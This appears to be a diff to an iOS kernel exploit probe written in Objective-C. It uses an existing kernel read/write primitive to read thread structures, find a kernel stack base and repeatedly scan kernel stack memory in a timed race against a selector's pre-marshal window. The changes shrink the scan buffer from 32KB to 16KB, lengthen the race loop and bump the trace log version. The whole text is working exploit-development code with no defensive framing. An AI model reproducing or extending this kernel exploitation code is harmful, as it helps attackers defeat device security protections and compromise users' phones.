@@ -546,9 +546,9 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
       signal(SIGPIPE, SIG_IGN);
       P1rInstallTrap();
       NSString* docsDir = NSSearchPathForDirectoriesInDomains(NSDocumentDirectory, NSUserDomainMask, YES).firstObject;
-      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1v.log"];
+      NSString* tracePath = [docsDir stringByAppendingPathComponent:@"txm_trace_1w.log"];
       gTraceFd = open([tracePath UTF8String], O_WRONLY | O_CREAT | O_TRUNC, 0644);
-      TXMP1_LOG(@"TXMP1 PROBE START v1v (traceFd=%d path=%@; cursor-gated pre-marshal sel41 race on Cat-A slots)", gTraceFd, tracePath);
+      TXMP1_LOG(@"TXMP1 PROBE START v1w (traceFd=%d path=%@; cursor-gated pre-marshal sel41 race on Cat-A slots)", gTraceFd, tracePath);
       int st = -1;
       for (int attempt = 0; attempt < 8; attempt++) {
           st = krw_init(^(NSString* line) { TXMP1_LOG(@"krw: %@", line); });
@@ -608,13 +608,16 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
           uint64_t ssRaw = TXMP1Read64(wThreadPort + 0x150);
           uint64_t ssCanon = RCDemoPointerForAccess(ssRaw);
           TXMP1_LOG(@"ksRaw=%#llx ssRaw=%#llx ssCanon=%#llx", (unsigned long long)ksRaw, (unsigned long long)ssRaw, (unsigned long long)ssCanon);
-          if (ssCanon >= gKmapMin && ssCanon < gKmapMax) {
+          if (ssCanon >= ksRaw && ssCanon < ksRaw + 0x4000ULL && (ksRaw & 0x3fffULL) == 0) {
               ssCanonGlobal = ssCanon;
-              ksBase = (ssCanon & ~0x3fffULL) - 0x4000ULL; // 16KB below SP page -> 32KB window covers stack frames around SP
+              ksBase = ksRaw; // true 16KB stack base (guard page is below ksRaw)
+          } else if ((ksRaw & 0x3fffULL) == 0 && ksRaw >= gKmapMin && ksRaw < gKmapMax) {
+              uint64_t probeW = 0;
+              if (krw_kreadbuf(ksRaw, &probeW, 8) == KRWStatusOK) ksBase = ksRaw;
           }
       }
       TXMP1_LOG(@"scanBase(ksBase)=%#llx ssCanon=%#llx valid=%d", (unsigned long long)ksBase, (unsigned long long)ssCanonGlobal, ksBase != 0);
-      uint8_t* buf = (uint8_t*)malloc(0x8000);
+      uint8_t* buf = (uint8_t*)malloc(0x4000);
       uint8_t allowAfter = allow0;
       int hitMode = 3;
 
@@ -632,16 +635,16 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
               while (1) {
                   clock_gettime(CLOCK_MONOTONIC, &sn);
                   double el = (double)(sn.tv_sec - s0.tv_sec) + (double)(sn.tv_nsec - s0.tv_nsec) / 1e9;
-                  if (el >= 1.5) break;
-                  if (krw_kreadbuf(ksBase, buf, 0x8000) != KRWStatusOK) continue;
-                  for (uint32_t o = 0x40; o <= 0x7f00; o += 8) {
+                  if (el >= 2.0) break;
+                  if (krw_kreadbuf(ksBase, buf, 0x4000) != KRWStatusOK) continue;
+                  for (uint32_t o = 0x40; o <= 0x3e00; o += 8) {
                       uint64_t csPtr = P1mRd64(buf + o + 8);
                       if (csPtr != ksBase + o + 0xd8) continue;
                       uint64_t pPtr = P1mRd64(buf + o);
                       if ((pPtr & 7) || pPtr < csPtr || (pPtr - csPtr) > 0x50 || ((pPtr - csPtr) & 0xf)) continue;
                       uint32_t pOff = (uint32_t)(pPtr - ksBase);
                       uint32_t csOff = (uint32_t)(csPtr - ksBase);
-                      if (pOff + 0x20 > 0x8000 || csOff + 8 > 0x8000 || pOff < 0x100) continue;
+                      if (pOff + 0x20 > 0x4000 || csOff + 8 > 0x4000 || pOff < 0x100) continue;
                       uint32_t sel = P1mRd32(buf + pOff);
                       uint32_t na = P1mRd32(buf + pOff + 0xc);
                       uint32_t nout = P1mRd32(buf + pOff + 0x10);
@@ -660,7 +663,7 @@ void DemoRunTxmProbe1(void (^completion)(BOOL passed)) {
                       }
                   }
               }
-              uint32_t rate = (uint32_t)((double)(gP1mOps[m] - ops0) / 1.5);
+              uint32_t rate = (uint32_t)((double)(gP1mOps[m] - ops0) / 2.0);
               if (rate > bestMRate) { bestMRate = rate; bestM = m; }
               TXMP1_LOG(@"HISTSCAN m=%d catAFrames=%llu opsRate=%u uniqueKeysSoFar=%d", m, (unsigned long long)catAframes, rate, nk);
           }
